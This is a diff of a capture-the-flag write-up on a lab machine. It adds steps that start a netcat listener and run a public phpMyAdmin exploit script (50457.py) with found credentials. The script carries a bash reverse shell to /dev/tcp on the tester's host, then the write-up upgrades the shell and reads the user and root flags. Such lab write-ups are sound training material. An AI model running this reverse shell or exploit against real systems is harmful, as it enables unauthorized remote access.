@@ -148,10 +148,34 @@ Then searchsploit using file name:
 
 Now we know the file path and can copy it to our directory to start!
 
-Ok so i started a python web server on my system
+Ok so i started a netcat listener for port 4444
 
-<img width="auto" height="auto" alt="image" src="https://github.com/user-attachments/assets/85478169-aae9-4825-843c-887edc495f73" />
+<img width="auto" height="auto" alt="{DF868A46-8692-4EB9-8F3A-CF6624C9F0C0}" src="https://github.com/user-attachments/assets/2083c5d9-2824-4799-b172-5154decf16c2" />
 
-<img width="277" height="67" alt="image" src="https://github.com/user-attachments/assets/cce0c6dc-31f5-4224-9333-1c79610feb65" />
+Then I ran this command to activate our backdoor: `python3 50457.py 10.0.5.28 80 /phpmyadmin gandalf shallnotpass "bash -c 'exec bash -i &>/dev/tcp/10.0.17.29/4444 <&1'"`
 
-<img width="298" height="127" alt="image" src="https://github.com/user-attachments/assets/9fe4e5b3-cdf7-485e-a91c-783c3de954b4" />
+<img width="auto" height="auto" alt="{BCFA2A54-868F-413E-83B9-67175AA1CFBE}" src="https://github.com/user-attachments/assets/8d1f04a5-b0cd-41b0-8d24-70cd2ebef3a3" />
+
+Back to the netcat listener we now have access, but not entirely.
+
+- Issue with the shell not displaying
+`python3 -c 'import pty; pty.spawn("/bin/bash")'`
+This should fix
+
+## User Flag
+```
+cd /
+ls
+cat user-flag.txt
+```
+<img width="auto" height="auto" alt="image" src="https://github.com/user-attachments/assets/cce0c6dc-31f5-4224-9333-1c79610feb65" />
+
+
+## Root Flag
+Switch users to gandalf with `su gandalf` then type the password we had found earlier cracking the hash: **gandalfthewhite**
+```
+cd ~
+ls
+cat root-flag.txt
+```
+<img width="auto" height="auto" alt="image" src="https://github.com/user-attachments/assets/9fe4e5b3-cdf7-485e-a91c-783c3de954b4" />
